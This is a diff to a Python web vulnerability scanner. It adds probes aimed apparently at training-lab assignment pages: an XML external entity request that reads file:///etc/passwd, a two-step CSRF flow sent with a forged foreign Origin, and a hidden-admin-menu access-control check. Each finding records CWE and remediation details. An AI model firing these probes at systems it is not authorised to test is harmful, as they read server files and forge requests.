@@ -1150,10 +1150,32 @@ class VulnScanner(BaseScanner):
         used to burn (~40 req/target, mostly against 500s).
         """
         oracle: List[Dict] = []
-        budget = 700
+        # Fair-share: ~4.5 req/target measured live; a flat 700
+        # starved late page groups (group probes skipped).
+        budget = max(700, 5 * len(catalog) + 100)
         groups = self._page_groups(catalog)
+        # Orphan catalog pages: every form fieldless (live XXE
+        # lesson), so no catalog target carries the page and group
+        # probes would never run there. Synthesize a group-only
+        # pseudo-target per such page from catalog_form findings.
+        grouped_pages = {g[0].get("page_url") for g in groups}
+        orphan_pages = []
+        if self._recon and hasattr(self._recon, "scan_results"):
+            for sr in self._recon.scan_results:
+                for f in sr.findings:
+                    meta = f.metadata if isinstance(
+                        getattr(f, "metadata", None), dict) else {}
+                    page = str(meta.get("page_url") or "")
+                    if meta.get("catalog_form") and page \
+                            and page not in grouped_pages \
+                            and page not in orphan_pages:
+                        orphan_pages.append(page)
+        for page in orphan_pages[:16]:
+            groups.append([{"page_url": page, "base_url": page,
+                            "param": "", "_orphan": True}])
         self._log(f"Assignment proof: {len(catalog)} catalog targets "
-                  f"in {len(groups)} page groups")
+                  f"in {len(groups)} page groups "
+                  f"({len(orphan_pages[:16])} orphan)")
         # Two lanes when a second disposable identity exists: page
         # context is per-session state, so groups sharing a session
         # must stay sequential, but distinct sessions can interleave.
@@ -1227,7 +1249,7 @@ class VulnScanner(BaseScanner):
                     sess, group[0], proxy)
                 # JWT group probes are pricier than per-target
                 # differentials; keep phase-budget headroom for them.
-                if getattr(self, "_requests_sent", 0) < budget - 200:
+                if getattr(self, "_requests_sent", 0) < budget - 100:
                     try:
                         await self._assignment_jwt_group(
                             sess, group, proxy, page_body,
@@ -1243,12 +1265,18 @@ class VulnScanner(BaseScanner):
                         await self._assignment_admin_group(
                             sess, group, proxy, page_body,
                             own_cookie=own_cookie)
+                        await self._assignment_csrf_flag_group(
+                            sess, group, proxy, page_body)
+                        await self._assignment_hidden_menu_group(
+                            sess, group, proxy, page_body)
                     except (aiohttp.ClientError,
                             asyncio.TimeoutError):
                         pass
                     # Group probes may move page context;
                     # re-prime before the per-target differentials.
                     await self._prime_page(sess, group[0], proxy)
+                if group[0].get("_orphan"):
+                    continue
                 for target in group:
                     if getattr(self, "_requests_sent", 0) >= budget:
                         return
@@ -1736,8 +1764,9 @@ class VulnScanner(BaseScanner):
                         for h in self._CSRF_FIELD_HINTS)
         state_change = bool(re.search(
             r"/(?:confirm|flag|transfer|payment|delete|update|"
-            r"review|feedback|subscribe|vote)(?:[/_]|$)", path,
-            re.IGNORECASE)) or param.lower() in ("confirm", "flag")
+            r"review|feedback|subscribe|vote)(?:[/_-]|$)", path,
+            re.IGNORECASE)) or param.lower() in ("confirm", "flag") \
+            or param.lower().startswith("confirm")
         if state_change and not has_token:
             if already("csrf"):
                 return True
@@ -1791,8 +1820,9 @@ class VulnScanner(BaseScanner):
         with an oracle flip and silent benign/undefined controls
         (a hardened parser may expand internal entities safely).
         """
-        from ..assignment_proof import (page_forms, success_state,
-                                       xxe_bodies, xxe_external_body)
+        from ..assignment_proof import (page_forms, success_quote,
+                                       success_state, xxe_bodies,
+                                       xxe_external_body)
 
         if not group or not page_body \
                 or not re.search(r"\bxml\b", page_body, re.IGNORECASE):
@@ -1803,9 +1833,10 @@ class VulnScanner(BaseScanner):
                      any(re.search(r"text|comment|message|content|"
                                    r"body|xml", x, re.IGNORECASE)
                          for x in f)
-                     or re.search(r"comment|xml", urlparse(a).path,
+                     or re.search(r"comment|xml|xxe",
+                                  urlparse(a).path,
                                   re.IGNORECASE))]
-        for _method, action, fields in forms[:2]:
+        for _method, action, fields in forms[:3]:
             if f"xxe:{action}" in getattr(self, "_assign_emitted",
                                           set()):
                 continue
@@ -1828,11 +1859,14 @@ class VulnScanner(BaseScanner):
                         errors="ignore")
 
             b_status, b_body = await post_xml(benign_body)
-            # Strong proof first: external entity file read.
+            # External entity file read. Live lesson endpoints flip
+            # the oracle without echoing file content (output null),
+            # so proof is flip + benign silent + nonexistent-file
+            # silent; a passwd signature, when echoed, is the quote.
             status, body = await post_xml(xxe_external_body(
                 field, "file:///etc/passwd"))
-            if "root:x:0:0:" in body \
-                    and success_state(body) is True \
+            if success_state(body) is True \
+                    and success_state(b_body) is not True \
                     and "root:x:0:0:" not in b_body:
                 c_status, c_body = await post_xml(xxe_external_body(
                     field, "file:///etc/wr-nonexistent123"))
@@ -1853,11 +1887,15 @@ class VulnScanner(BaseScanner):
                         payload="<!ENTITY wrxxe SYSTEM "
                                 "\"file:///etc/passwd\">",
                         status=status, body=body,
-                        quote="root:x:0:0:",
-                        delta=("XML external entity returned passwd "
-                               "signature and success=True; benign "
-                               "XML and nonexistent-file controls "
-                               "silent"),
+                        quote=("root:x:0:0:"
+                               if "root:x:0:0:" in body
+                               else success_quote(body)),
+                        delta=("XML external entity (file:///etc/"
+                               "passwd) flipped success=True"
+                               + (" with passwd signature"
+                                  if "root:x:0:0:" in body else "")
+                               + "; benign XML and nonexistent-file "
+                               "controls silent"),
                         controls={"benign_status": b_status,
                                   "benign_success":
                                       success_state(b_body),
@@ -1978,6 +2016,188 @@ class VulnScanner(BaseScanner):
                           "unauth_success": success_state(u_body),
                           "sibling_status": c_status,
                           "sibling_success": success_state(c_body)},
+                cwe="CWE-862",
+                remediation="Enforce role authorization server-side "
+                            "on every administrative function; "
+                            "hiding links is not access control.",
+                owasp="A01:2021 Broken Access Control")
+
+    async def _assignment_csrf_flag_group(self, session, group, proxy,
+                                          page_body) -> None:
+        """Two-step CSRF flag flow on one catalog page.
+
+        Shape: a trigger form whose submission returns a flag value
+        in JSON, plus a confirm-flag form on the same page. Both
+        submissions carry a foreign Origin and no token; proof is
+        garbage-flag control silent, harvested-flag flip. A page
+        that requires a real CSRF token never yields the flag to a
+        foreign-origin trigger, so secure twins stay silent.
+        """
+        from ..assignment_proof import (flag_value, page_forms,
+                                       success_quote, success_state)
+
+        if not group or not page_body:
+            return
+        page_url = group[0].get("page_url") or ""
+        forms = [(a, f) for m, a, f in page_forms(page_body, page_url)
+                 if m == "POST"]
+        confirm = next(
+            ((a, f) for a, f in forms if any(
+                re.search(r"confirm.*flag|flag.*confirm", x,
+                          re.IGNORECASE) for x in f)), None)
+        if not confirm:
+            return
+        c_action, c_fields = confirm
+        c_field = next(x for x in c_fields if re.search(
+            r"confirm.*flag|flag.*confirm", x, re.IGNORECASE))
+        if f"csrf-flag:{c_action}" in getattr(
+                self, "_assign_emitted", set()):
+            return
+        triggers = [(a, f) for a, f in forms if a != c_action and (
+            any(re.search(r"csrf|flag", x, re.IGNORECASE) for x in f)
+            or re.search(r"flag", urlparse(a).path, re.IGNORECASE))]
+        if not triggers:
+            return
+        foreign = {"Origin": "https://foreign.example",
+                   "Referer": "https://foreign.example/attack"}
+
+        async def post(action, data):
+            self._requests_sent = getattr(
+                self, "_requests_sent", 0) + 1
+            try:
+                async with session.post(
+                        action, data=data, headers=foreign,
+                        proxy=proxy, allow_redirects=True) as resp:
+                    return resp.status, await resp.text(
+                        errors="ignore")
+            except (aiohttp.ClientError, asyncio.TimeoutError):
+                return 0, ""
+
+        # Garbage-flag control first: confirm must stay silent.
+        g_status, g_body = await post(
+            c_action, {c_field: "wrgarbage123"})
+        if success_state(g_body) is True:
+            return
+        for t_action, t_fields in triggers[:2]:
+            data = {f: "true" for f in t_fields
+                    if re.search(r"csrf|flag|confirm", f,
+                                 re.IGNORECASE)}
+            if not data and t_fields:
+                data = {t_fields[0]: "true"}
+            t_status, t_body = await post(t_action, data)
+            flag = flag_value(t_body)
+            if not flag or success_state(t_body) is not True:
+                continue
+            status, body = await post(c_action, {c_field: flag})
+            if success_state(body) is not True:
+                continue
+            if self._assign_dedupe(f"csrf-flag:{c_action}"):
+                return
+            self._emit_assignment(
+                {"base_url": c_action, "param": c_field,
+                 "method": "POST", "page_url": page_url,
+                 "all_params": {}, "original": "",
+                 "content_type": "form"},
+                title=f"CSRF: {c_field} @ "
+                      f"{urlparse(c_action).path}",
+                severity=Severity.HIGH,
+                vuln_type="CSRF (assignment flag-flow proof)",
+                payload=f"{c_field}=<flag from foreign-origin "
+                        f"trigger> (foreign Origin, no token)",
+                status=status, body=body,
+                quote=success_quote(body),
+                delta=("Foreign-origin trigger returned a flag and "
+                       "foreign-origin confirm flipped success=True; "
+                       "garbage-flag control silent"),
+                controls={"garbage_status": g_status,
+                          "garbage_success": success_state(g_body),
+                          "trigger_status": t_status,
+                          "trigger_success": success_state(t_body)},
+                cwe="CWE-352",
+                remediation="Require an unpredictable CSRF token "
+                            "and verify Origin/Referer on "
+                            "state-changing requests.",
+                owasp="A01:2021 Broken Access Control")
+            return
+
+    async def _assignment_hidden_menu_group(self, session, group,
+                                            proxy, page_body) -> None:
+        """Hidden-menu assignment form answered from page links.
+
+        Shape: POST form with hiddenMenu*/hidden_menu* fields on a
+        page carrying admin-ish links. The server flips only when
+        the submitted names match the menu items it hides from
+        this session -- authorization by obscurity, proven by a
+        garbage-names control staying silent.
+        """
+        from ..assignment_proof import (admin_menu_names, page_forms,
+                                       success_quote, success_state)
+
+        if not group or not page_body:
+            return
+        page_url = group[0].get("page_url") or ""
+        names = admin_menu_names(page_body)
+        if not names:
+            return
+        for method, action, fields in page_forms(page_body, page_url):
+            menu_fields = [f for f in fields if re.search(
+                r"hidden_?menu|menu.*hidden", f, re.IGNORECASE)]
+            if method != "POST" or not menu_fields:
+                continue
+            if f"hidden-menu:{action}" in getattr(
+                    self, "_assign_emitted", set()):
+                continue
+
+            async def post(data):
+                self._requests_sent = getattr(
+                    self, "_requests_sent", 0) + 1
+                try:
+                    async with session.post(
+                            action, data=data, proxy=proxy,
+                            allow_redirects=True) as resp:
+                        return resp.status, await resp.text(
+                            errors="ignore")
+                except (aiohttp.ClientError,
+                        asyncio.TimeoutError):
+                    return 0, ""
+
+            g_status, g_body = await post(
+                {f: "wrgarbage123" for f in menu_fields})
+            if success_state(g_body) is True:
+                continue
+            # Distinct candidate names per field, link-text order.
+            seen, picks = set(), []
+            for n in names:
+                if n.lower() not in seen:
+                    seen.add(n.lower())
+                    picks.append(n)
+            if len(picks) < len(menu_fields):
+                continue
+            data = dict(zip(menu_fields, picks))
+            status, body = await post(data)
+            if success_state(body) is not True:
+                continue
+            if self._assign_dedupe(f"hidden-menu:{action}"):
+                continue
+            self._emit_assignment(
+                {"base_url": action, "param": menu_fields[0],
+                 "method": "POST", "page_url": page_url,
+                 "all_params": {}, "original": "",
+                 "content_type": "form"},
+                title="Missing Function-Level Access Control: "
+                      f"{urlparse(action).path}",
+                severity=Severity.HIGH,
+                vuln_type="Missing Function-Level Access Control "
+                          "(assignment hidden-menu proof)",
+                payload="<hidden menu names harvested from page "
+                        "links>",
+                status=status, body=body,
+                quote=success_quote(body),
+                delta=("Server confirmed the menu items it hides "
+                       f"from this session ({', '.join(picks[:len(menu_fields)])}); "
+                       "garbage-names control silent"),
+                controls={"garbage_status": g_status,
+                          "garbage_success": success_state(g_body)},
                 cwe="CWE-862",
                 remediation="Enforce role authorization server-side "
                             "on every administrative function; "
